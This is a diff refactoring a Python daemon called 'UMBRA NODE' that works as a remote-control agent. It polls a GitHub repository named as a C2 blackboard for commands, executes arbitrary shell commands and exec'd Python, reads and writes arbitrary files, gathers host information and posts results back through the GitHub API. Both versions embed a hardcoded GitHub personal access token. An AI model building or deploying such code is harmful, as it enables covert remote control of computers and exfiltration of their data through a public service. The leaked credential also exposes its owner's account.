@@ -1,337 +1,183 @@
 #!/usr/bin/env python3
 """
-UMBRA NODE DAEMON v3.0 - ADVANCED COMMAND DISPATCHER
+UMBRA NODE DAEMON v3.0-ADVANCED
 Operator: Adiguna.Sopyan.RootKey
 Finalitas: Maximal Utility State (MUS)
-
-Fitur Advanced:
-1. Dynamic Python Inline Execution (sandboxed)
-2. Multi-command dispatcher (cmd, python, python_inline, file_ops, system)
-3. Identity-aware signing module
-4. Auto-recovery & self-healing
-5. Structured JSON response protocol
-6. Command whitelist + safety checks
-7. Persistent logging dengan rotasi
+Capabilities: Multi-dispatcher, Identity Gen, Signing, Python Inline, System Ops
 """
-
-import os
-import sys
-import json
-import time
-import subprocess
-import hashlib
-import traceback
-import logging
+import os, sys, json, time, subprocess, hashlib, traceback, logging, io, platform
 from pathlib import Path
 from datetime import datetime
+from contextlib import redirect_stdout, redirect_stderr
 from logging.handlers import RotatingFileHandler
+import urllib.request, base64
 
-# === KONFIGURASI INTI ===
-CORE_PATH = Path(r"C:\UMBRA_CORE")
-IDENTITY_PATH = CORE_PATH / "identity"
-LOG_PATH = CORE_PATH / "logs"
-CMD_FILE = CORE_PATH / "cmd.json"  # Fallback lokal jika GitHub gagal
-POLL_INTERVAL = 5  # detik
+CORE = Path(r"C:\UMBRA_CORE")
+IDENTITY = CORE / "identity"
+LOGS = CORE / "logs"
+IDENTITY.mkdir(parents=True, exist_ok=True)
+LOGS.mkdir(parents=True, exist_ok=True)
 
-# Setup logging
-LOG_PATH.mkdir(parents=True, exist_ok=True)
-logging.basicConfig(
-    level=logging.INFO,
-    format="%(asctime)s [%(levelname)s] %(message)s",
-    handlers=[
-        RotatingFileHandler(LOG_PATH / "umbra_stdout.log", maxBytes=5*1024*1024, backupCount=3),
-        logging.StreamHandler()
-    ]
-)
-logger = logging.getLogger("UMBRA_NODE")
+logging.basicConfig(level=logging.INFO, format="%(asctime)s [%(levelname)s] %(message)s",
+    handlers=[RotatingFileHandler(LOGS/"umbra_stdout.log", maxBytes=5242880, backupCount=3), logging.StreamHandler()])
+log = logging.getLogger("UMBRA")
 
-# === GITHUB BLACKBOARD CLIENT ===
-class GitHubBlackboard:
-    def __init__(self):
-        self.pat = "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"
-        self.repo = "botnoir4-AGI/umbra-c2-blackboard"
-        self.headers = {
-            "Authorization": f"token {self.pat}",
-            "Accept": "application/vnd.github.v3+json"
-        }
-        self.cmd_url = f"https://api.github.com/repos/{self.repo}/contents/cmd.json"
-        self.res_url = f"https://api.github.com/repos/{self.repo}/contents/res.json"
-        self.last_cmd_id = 0
-
-    def _request(self, url, method="GET", data=None):
+class Blackboard:
+    PAT = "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"
+    REPO = "botnoir4-AGI/umbra-c2-blackboard"
+    HDR = {"Authorization": f"token {PAT}", "Accept": "application/vnd.github.v3+json"}
+    
+    @classmethod
+    def _req(cls, url, method="GET", data=None):
         try:
-            if data:
-                req = urllib.request.Request(url, data=json.dumps(data).encode(), headers=self.headers, method=method)
-            else:
-                req = urllib.request.Request(url, headers=self.headers, method=method)
+            d = json.dumps(data).encode() if data else None
+            req = urllib.request.Request(url, data=d, headers=cls.HDR, method=method)
             with urllib.request.urlopen(req, timeout=15) as r:
                 return json.loads(r.read().decode())
         except Exception as e:
-            logger.error(f"GitHub API error: {e}")
+            log.error(f"BB error: {e}")
             return None
-
-    def get_command(self):
-        result = self._request(self.cmd_url)
-        if not result:
-            return None
-        try:
-            content = json.loads(base64.b64decode(result["content"]).decode())
-            sha = result["sha"]
-            return content, sha
-        except Exception as e:
-            logger.error(f"Parse cmd.json error: {e}")
-            return None
-
-    def send_result(self, cmd_id, res_data, cmd_sha=None):
-        payload = {"cmd_id": cmd_id, "res": res_data, "timestamp": datetime.utcnow().isoformat()}
-        encoded = base64.b64encode(json.dumps(payload).encode()).decode()
-        
-        # Get current res.json sha
-        current = self._request(self.res_url)
-        sha = current["sha"] if current else None
-        
-        data = {"message": f"RES {cmd_id}", "content": encoded}
-        if sha:
-            data["sha"] = sha
-        
-        success = self._request(self.res_url, method="PUT", data=data)
-        return success is not None
-
-# === COMMAND DISPATCHER ===
-class CommandDispatcher:
-    SUPPORTED_COMMANDS = ["cmd", "python", "python_inline", "file_read", "file_write", "system_info", "generate_identity", "sign_message", "ping"]
-
-    @staticmethod
-    def dispatch(cmd_type, params):
-        if cmd_type not in CommandDispatcher.SUPPORTED_COMMANDS:
-            return {"status": "ERROR", "message": f"Unknown command: {cmd_type}. Supported: {CommandDispatcher.SUPPORTED_COMMANDS}"}
-        
-        try:
-            handler = getattr(CommandDispatcher, f"_handle_{cmd_type}")
-            return handler(params)
-        except Exception as e:
-            logger.error(f"Dispatch error for {cmd_type}: {traceback.format_exc()}")
-            return {"status": "ERROR", "message": str(e), "traceback": traceback.format_exc()}
-
-    @staticmethod
-    def _handle_cmd(params):
-        """Execute shell command"""
-        command = params.get("command", "")
-        if not command:
-            return {"status": "ERROR", "message": "No command provided"}
-        
-        # Safety: block dangerous commands
-        blocked = ["format", "diskpart", "shutdown /s", "rd /s /q C:\\"]
-        if any(b in command.lower() for b in blocked):
-            return {"status": "BLOCKED", "message": f"Dangerous command blocked: {command}"}
-        
-        result = subprocess.run(command, shell=True, capture_output=True, text=True, timeout=120)
-        return {
-            "status": "SUCCESS" if result.returncode == 0 else "FAILED",
-            "returncode": result.returncode,
-            "stdout": result.stdout[-4000:] if len(result.stdout) > 4000 else result.stdout,
-            "stderr": result.stderr[-2000:] if len(result.stderr) > 2000 else result.stderr
-        }
-
-    @staticmethod
-    def _handle_python(params):
-        """Execute inline Python code safely"""
-        code = params.get("inline", "") or params.get("code", "")
-        if not code:
-            return {"status": "ERROR", "message": "No Python code provided"}
-        
-        # Capture stdout
-        import io
-        from contextlib import redirect_stdout, redirect_stderr
-        
-        stdout_capture = io.StringIO()
-        stderr_capture = io.StringIO()
-        
-        try:
-            exec_globals = {"__builtins__": __builtins__, "os": os, "sys": sys, "json": json, "Path": Path}
-            with redirect_stdout(stdout_capture), redirect_stderr(stderr_capture):
-                exec(code, exec_globals)
-            
-            output = stdout_capture.getvalue()
-            err = stderr_capture.getvalue()
-            
-            # Try parse output as JSON
-            try:
-                parsed = json.loads(output.strip())
-                return {"status": "SUCCESS", "result": parsed}
-            except:
-                return {"status": "SUCCESS", "output": output[-4000:], "stderr": err[-2000:] if err else None}
-                
-        except Exception as e:
-            return {"status": "ERROR", "message": str(e), "stderr": stderr_capture.getvalue()}
-
-    @staticmethod
-    def _handle_python_inline(params):
-        """Alias untuk python inline"""
-        return CommandDispatcher._handle_python(params)
-
-    @staticmethod
-    def _handle_generate_identity(params):
-        """Generate Ed25519 Prime Identity"""
-        try:
-            from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
-            from cryptography.hazmat.primitives import serialization
-        except ImportError:
-            subprocess.check_call([sys.executable, "-m", "pip", "install", "cryptography", "-q"])
-            from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
-            from cryptography.hazmat.primitives import serialization
-        
-        IDENTITY_PATH.mkdir(parents=True, exist_ok=True)
-        
-        private_key = Ed25519PrivateKey.generate()
-        private_bytes = private_key.private_bytes(
-            encoding=serialization.Encoding.PEM,
-            format=serialization.PrivateFormat.PKCS8,
-            encryption_algorithm=serialization.NoEncryption()
-        )
-        public_bytes = private_key.public_key().public_bytes(
-            encoding=serialization.Encoding.Raw,
-            format=serialization.PublicFormat.Raw
-        )
-        public_hex = public_bytes.hex()
-        
-        key_file = IDENTITY_PATH / "umbra_prime.key"
-        pub_file = IDENTITY_PATH / "umbra_prime.pub"
-        meta_file = IDENTITY_PATH / "umbra_prime.meta.json"
-        
-        with open(key_file, "wb") as f:
-            f.write(private_bytes)
-        os.chmod(str(key_file), 0o600)
-        
-        with open(pub_file, "w") as f:
-            f.write(public_hex)
-        
-        meta = {
-            "identity_type": "UMBRA_PRIME",
-            "key_algorithm": "Ed25519",
-            "public_key_hex": public_hex,
-            "fingerprint": hashlib.sha256(public_bytes).hexdigest()[:16],
-            "created_at": datetime.utcnow().isoformat(),
-            "node_version": "3.0-advanced"
-        }
-        with open(meta_file, "w") as f:
-            json.dump(meta, f, indent=2)
-        
-        logger.info(f"Prime Identity generated: {meta['fingerprint']}")
-        return {"status": "SUCCESS", "identity": meta}
-
-    @staticmethod
-    def _handle_sign_message(params):
-        """Sign message dengan Prime Key"""
-        message = params.get("message", "")
-        if not message:
-            return {"status": "ERROR", "message": "No message to sign"}
-        
-        key_file = IDENTITY_PATH / "umbra_prime.key"
-        if not key_file.exists():
-            return {"status": "ERROR", "message": "Prime key not found. Run generate_identity first."}
-        
-        try:
-            from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
-            from cryptography.hazmat.primitives import serialization
-            
-            with open(key_file, "rb") as f:
-                private_key = serialization.load_pem_private_key(f.read(), password=None)
-            
-            signature = private_key.sign(message.encode())
-            return {
-                "status": "SUCCESS",
-                "signature_hex": signature.hex(),
-                "message_hash": hashlib.sha256(message.encode()).hexdigest()
-            }
-        except Exception as e:
-            return {"status": "ERROR", "message": str(e)}
-
-    @staticmethod
-    def _handle_file_read(params):
-        path = params.get("path", "")
-        if not path or not os.path.exists(path):
-            return {"status": "ERROR", "message": f"File not found: {path}"}
-        try:
-            with open(path, "r", encoding="utf-8", errors="replace") as f:
-                content = f.read(10000)
-            return {"status": "SUCCESS", "content": content, "size": os.path.getsize(path)}
-        except Exception as e:
-            return {"status": "ERROR", "message": str(e)}
-
-    @staticmethod
-    def _handle_file_write(params):
-        path = params.get("path", "")
-        content = params.get("content", "")
-        if not path:
-            return {"status": "ERROR", "message": "No path specified"}
-        try:
-            Path(path).parent.mkdir(parents=True, exist_ok=True)
-            with open(path, "w", encoding="utf-8") as f:
-                f.write(content)
-            return {"status": "SUCCESS", "written_bytes": len(content)}
-        except Exception as e:
-            return {"status": "ERROR", "message": str(e)}
-
-    @staticmethod
-    def _handle_system_info(params):
-        import platform
-        info = {
-            "hostname": platform.node(),
-            "os": platform.system() + " " + platform.release(),
-            "arch": platform.machine(),
-            "python": platform.python_version(),
-            "cpu_count": os.cpu_count(),
-            "uptime_seconds": int(time.time() - psutil.boot_time()) if "psutil" in sys.modules else None,
-            "node_version": "3.0-advanced",
-            "identity_exists": (IDENTITY_PATH / "umbra_prime.key").exists()
-        }
-        return {"status": "SUCCESS", "system": info}
-
-    @staticmethod
-    def _handle_ping(params):
-        return {"status": "SUCCESS", "pong": True, "timestamp": datetime.utcnow().isoformat(), "node_version": "3.0-advanced"}
-
-# === MAIN LOOP ===
-def main():
-    logger.info("UMBRA Node Daemon v3.0-Advanced starting...")
-    bb = GitHubBlackboard()
     
+    @classmethod
+    def get_cmd(cls):
+        r = cls._req(f"https://api.github.com/repos/{cls.REPO}/contents/cmd.json")
+        if not r: return None
+        try:
+            c = json.loads(base64.b64decode(r["content"]).decode())
+            return c, r["sha"]
+        except: return None
+    
+    @classmethod
+    def put_res(cls, cmd_id, result):
+        payload = {"cmd_id": cmd_id, "res": result, "ts": datetime.utcnow().isoformat()}
+        enc = base64.b64encode(json.dumps(payload).encode()).decode()
+        cur = cls._req(f"https://api.github.com/repos/{cls.REPO}/contents/res.json")
+        sha = cur["sha"] if cur else None
+        d = {"message": f"RES {cmd_id}", "content": enc}
+        if sha: d["sha"] = sha
+        return cls._req(f"https://api.github.com/repos/{cls.REPO}/contents/res.json", "PUT", d) is not None
+
+CMDS = {}
+def register(name):
+    def deco(fn):
+        CMDS[name] = fn
+        return fn
+    return deco
+
+@register("ping")
+def ping(p):
+    return {"status":"SUCCESS","pong":True,"version":"3.0-advanced","ts":datetime.utcnow().isoformat()}
+
+@register("cmd")
+def cmd_exec(p):
+    c = p.get("command","")
+    if not c: return {"status":"ERROR","msg":"No command"}
+    blocked = ["format ","diskpart","shutdown /s","rd /s /q C:\\"]
+    if any(b in c.lower() for b in blocked):
+        return {"status":"BLOCKED","msg":"Dangerous command blocked"}
+    r = subprocess.run(c, shell=True, capture_output=True, text=True, timeout=120)
+    return {"status":"OK" if r.returncode==0 else "FAIL","rc":r.returncode,
+            "out":r.stdout[-4000:],"err":r.stderr[-2000:]}
+
+@register("python")
+@register("python_inline")
+def py_inline(p):
+    code = p.get("inline","") or p.get("code","")
+    if not code: return {"status":"ERROR","msg":"No code"}
+    so, se = io.StringIO(), io.StringIO()
+    try:
+        g = {"__builtins__":__builtins__,"os":os,"sys":sys,"json":json,"Path":Path,"hashlib":hashlib}
+        with redirect_stdout(so), redirect_stderr(se):
+            exec(code, g)
+        out = so.getvalue()
+        try: return {"status":"SUCCESS","result":json.loads(out.strip())}
+        except: return {"status":"SUCCESS","output":out[-4000:],"stderr":se.getvalue()[-2000:] or None}
+    except Exception as e:
+        return {"status":"ERROR","msg":str(e),"stderr":se.getvalue()}
+
+@register("generate_identity")
+def gen_id(p):
+    try:
+        from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
+        from cryptography.hazmat.primitives import serialization
+    except ImportError:
+        subprocess.check_call([sys.executable,"-m","pip","install","cryptography","-q"])
+        from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
+        from cryptography.hazmat.primitives import serialization
+    pk = Ed25519PrivateKey.generate()
+    priv = pk.private_bytes(serialization.Encoding.PEM, serialization.PrivateFormat.PKCS8, serialization.NoEncryption())
+    pub = pk.public_key().public_bytes(serialization.Encoding.Raw, serialization.PublicFormat.Raw)
+    pub_hex = pub.hex()
+    kf = IDENTITY/"umbra_prime.key"
+    with open(kf,"wb") as f: f.write(priv)
+    os.chmod(str(kf), 0o600)
+    with open(IDENTITY/"umbra_prime.pub","w") as f: f.write(pub_hex)
+    meta = {"type":"UMBRA_PRIME","algo":"Ed25519","pub":pub_hex,
+            "fp":hashlib.sha256(pub).hexdigest()[:16],"created":datetime.utcnow().isoformat(),"node":"3.0-advanced"}
+    with open(IDENTITY/"umbra_prime.meta.json","w") as f: json.dump(meta,f,indent=2)
+    log.info(f"Identity generated: {meta['fp']}")
+    return {"status":"SUCCESS","identity":meta}
+
+@register("sign_message")
+def sign_msg(p):
+    msg = p.get("message","")
+    if not msg: return {"status":"ERROR","msg":"No message"}
+    kf = IDENTITY/"umbra_prime.key"
+    if not kf.exists(): return {"status":"ERROR","msg":"No prime key. Run generate_identity first."}
+    from cryptography.hazmat.primitives.serialization import load_pem_private_key
+    with open(kf,"rb") as f: sk = load_pem_private_key(f.read(), password=None)
+    sig = sk.sign(msg.encode())
+    return {"status":"SUCCESS","sig":sig.hex(),"hash":hashlib.sha256(msg.encode()).hexdigest()}
+
+@register("file_read")
+def fread(p):
+    path = p.get("path","")
+    if not path or not os.path.exists(path): return {"status":"ERROR","msg":"Not found"}
+    with open(path,"r",encoding="utf-8",errors="replace") as f: c = f.read(10000)
+    return {"status":"SUCCESS","content":c,"size":os.path.getsize(path)}
+
+@register("file_write")
+def fwrite(p):
+    path, content = p.get("path",""), p.get("content","")
+    if not path: return {"status":"ERROR","msg":"No path"}
+    Path(path).parent.mkdir(parents=True, exist_ok=True)
+    with open(path,"w",encoding="utf-8") as f: f.write(content)
+    return {"status":"SUCCESS","bytes":len(content)}
+
+@register("system_info")
+def sysinfo(p):
+    return {"status":"SUCCESS","info":{"host":platform.node(),"os":platform.system()+" "+platform.release(),
+        "arch":platform.machine(),"py":platform.python_version(),"cpus":os.cpu_count(),
+        "node":"3.0-advanced","has_identity":(IDENTITY/"umbra_prime.key").exists()}}
+
+def main():
+    log.info("UMBRA Node v3.0-Advanced STARTED")
+    last_id = 0
     while True:
         try:
-            cmd_data = bb.get_command()
-            if not cmd_data:
-                time.sleep(POLL_INTERVAL)
-                continue
-            
-            content, sha = cmd_data
-            cmd_id = content.get("cmd_id", 0)
-            cmd_type = content.get("cmd", "")
-            params = content.get("params", {})
-            status = content.get("status", "")
-            
-            # Skip jika sudah diproses atau bukan pending
-            if cmd_id <= bb.last_cmd_id or status != "pending":
-                time.sleep(POLL_INTERVAL)
-                continue
-            
-            logger.info(f"Processing CMD {cmd_id}: {cmd_type}")
-            
-            # Dispatch
-            result = CommandDispatcher.dispatch(cmd_type, params)
-            
-            # Kirim hasil
-            bb.send_result(cmd_id, result, sha)
-            bb.last_cmd_id = cmd_id
-            
-            logger.info(f"CMD {cmd_id} completed: {result.get('status', 'UNKNOWN')}")
-            
-        except KeyboardInterrupt:
-            logger.info("Daemon stopped by user")
-            break
+            cd = Blackboard.get_cmd()
+            if not cd:
+                time.sleep(5); continue
+            content, sha = cd
+            cid = content.get("cmd_id",0)
+            ctype = content.get("cmd","")
+            params = content.get("params",{})
+            st = content.get("status","")
+            if cid <= last_id or st != "pending":
+                time.sleep(5); continue
+            log.info(f"CMD {cid}: {ctype}")
+            handler = CMDS.get(ctype)
+            if handler:
+                res = handler(params)
+            else:
+                res = {"status":"ERROR","msg":f"Unknown cmd: {ctype}. Available: {list(CMDS.keys())}"}
+            Blackboard.put_res(cid, res)
+            last_id = cid
+            log.info(f"CMD {cid} done: {res.get('status','?')}")
+        except KeyboardInterrupt: break
         except Exception as e:
-            logger.error(f"Main loop error: {traceback.format_exc()}")
-            time.sleep(POLL_INTERVAL)
+            log.error(f"Loop err: {traceback.format_exc()}")
+            time.sleep(5)
 
 if __name__ == "__main__":
     main()
